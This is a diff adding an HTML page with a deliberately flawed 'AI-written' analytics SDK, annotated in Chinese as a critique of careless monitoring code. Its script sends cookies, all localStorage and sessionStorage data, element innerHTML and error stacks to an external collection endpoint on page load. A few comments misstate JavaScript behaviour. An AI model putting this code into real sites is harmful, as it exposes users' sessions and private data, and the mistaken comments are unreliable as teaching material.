@@ -1,0 +1,180 @@
+<!DOCTYPE html>
+<html lang="zh">
+<head>
+    <meta charset="UTF-8">
+    <title>Analytics SDK (AI Version)</title>
+    <!-- AI 以为 CSP 能限制监控脚本 -->
+    <meta http-equiv="Content-Security-Policy" content="script-src 'self' https://analytics.cdn.com; connect-src https://analytics.api.com;">
+    <style>
+        body { font-family: sans-serif; }
+        .tracked { background: #f0f0f0; padding: 5px; margin: 2px; }
+    </style>
+</head>
+<body>
+    <h1>Welcome to Our Site</h1>
+    <div id="app">
+        <input type="text" id="username" placeholder="用户名">
+        <button onclick="trackClick('login_btn')">登录</button>
+        <div class="tracked">敏感区域 A</div>
+        <div class="tracked">敏感区域 B</div>
+    </div>
+
+    <script>
+        // ========== AI 的“全局监控 SDK” ==========
+        // AI 以为 IIFE 能隔离作用域，但变量依然隐式全局
+        (function() {
+            // 隐式全局变量：tracker, observer, perfObserver
+            var tracker = {
+                endpoint: 'https://analytics.api.com/collect',
+                sessionId: Date.now() + Math.random()
+            };
+
+            // AI 以为 sendBeacon 是“安全”的
+            function sendData(data) {
+                // FATAL: 未净化数据直接外传
+                var payload = JSON.stringify(data);
+                if (navigator.sendBeacon) {
+                    navigator.sendBeacon(tracker.endpoint, payload);
+                } else {
+                    // 降级方案，AI 忘了这是同步 XHR
+                    var xhr = new XMLHttpRequest();
+                    xhr.open('POST', tracker.endpoint, false);
+                    xhr.send(payload);
+                }
+            }
+
+            // ========== AI 的“全站 DOM 监控” ==========
+            // FATAL: 监控整个 body，无差别收集 DOM 变化
+            observer = new MutationObserver(function(mutations) {
+                mutations.forEach(function(mutation) {
+                    if (mutation.type === 'childList') {
+                        mutation.addedNodes.forEach(function(node) {
+                            if (node.nodeType === 1) { // Element node
+                                // FATAL: 收集 innerHTML，包含用户输入
+                                sendData({
+                                    type: 'dom_change',
+                                    tag: node.tagName,
+                                    html: node.innerHTML, // 泄露敏感内容
+                                    timestamp: Date.now()
+                                });
+                            }
+                        });
+                    }
+                });
+            });
+
+            // AI 以为监控 body 是合理的
+            observer.observe(document.body, {
+                childList: true,
+                subtree: true,
+                attributes: true,
+                characterData: true
+            });
+
+            // ========== AI 的“全量错误监控” ==========
+            // FATAL: 劫持全局错误
+            window.onerror = function(message, source, lineno, colno, error) {
+                sendData({
+                    type: 'error',
+                    message: message,
+                    source: source,
+                    lineno: lineno,
+                    colno: colno,
+                    stack: error ? error.stack : '', // 泄露堆栈信息
+                    userAgent: navigator.userAgent,
+                    cookies: document.cookie // 泄露 Cookie
+                });
+                // AI 忘了阻止默认行为，可能导致错误重复上报
+                return true;
+            };
+
+            // ========== AI 的“性能监控” ==========
+            // ERROR: 高频上报性能数据
+            perfObserver = new PerformanceObserver(function(list) {
+                var entries = list.getEntries();
+                entries.forEach(function(entry) {
+                    sendData({
+                        type: 'performance',
+                        name: entry.name,
+                        duration: entry.duration,
+                        startTime: entry.startTime,
+                        entryType: entry.entryType
+                    });
+                });
+            });
+
+            // AI 以为监控所有性能条目是合理的
+            perfObserver.observe({ entryTypes: ['navigation', 'resource', 'paint', 'layout-shift'] });
+
+            // ========== AI 的“用户行为监控” ==========
+            // WARNING: 监听所有点击事件
+            document.addEventListener('click', function(e) {
+                var target = e.target;
+                sendData({
+                    type: 'click',
+                    tag: target.tagName,
+                    id: target.id,
+                    className: target.className,
+                    text: target.textContent, // 泄露按钮文本（可能含敏感信息）
+                    x: e.clientX,
+                    y: e.clientY
+                });
+            });
+
+            // ========== AI 的“Storage 监控” ==========
+            // FATAL: 读取并上传所有 Storage 数据
+            function collectStorage() {
+                var storageData = {
+                    localStorage: {},
+                    sessionStorage: {}
+                };
+                for (var i = 0; i < localStorage.length; i++) {
+                    var key = localStorage.key(i);
+                    storageData.localStorage[key] = localStorage.getItem(key);
+                }
+                for (var j = 0; j < sessionStorage.length; j++) {
+                    var key = sessionStorage.key(j);
+                    storageData.sessionStorage[key] = sessionStorage.getItem(key);
+                }
+                sendData({ type: 'storage', data: storageData });
+            }
+
+            // AI 以为初始化时收集 Storage 是合理的
+            collectStorage();
+
+            // ========== AI 的“页面生命周期监控” ==========
+            document.addEventListener('visibilitychange', function() {
+                sendData({
+                    type: 'visibility',
+                    hidden: document.hidden,
+                    timestamp: Date.now()
+                });
+            });
+
+            window.addEventListener('beforeunload', function() {
+                sendData({ type: 'unload', timestamp: Date.now() });
+            });
+
+            // ========== AI 的“冗余监控代码” ==========
+            // 为了凑 500 行，AI 会复制大量“看起来专业”的监控函数
+            function trackEvent_001(name) { sendData({ event: name }); }
+            function trackEvent_002(name) { sendData({ event: name }); }
+            // ... 复制 50 次 ...
+            function trackEvent_050(name) { sendData({ event: name }); }
+
+            // 初始化标记
+            sendData({ type: 'init', sessionId: tracker.sessionId });
+
+        })(); // IIFE 结束，但内部变量已隐式全局
+
+        // AI 以为 IIFE 外的代码是“安全的”
+        // 实际上，observer, perfObserver 等变量已泄露
+        setTimeout(function() {
+            // 尝试访问“私有”变量
+            if (typeof observer !== 'undefined') {
+                console.log('Observer is global:', observer);
+            }
+        }, 1000);
+    </script>
+</body>
+</html>
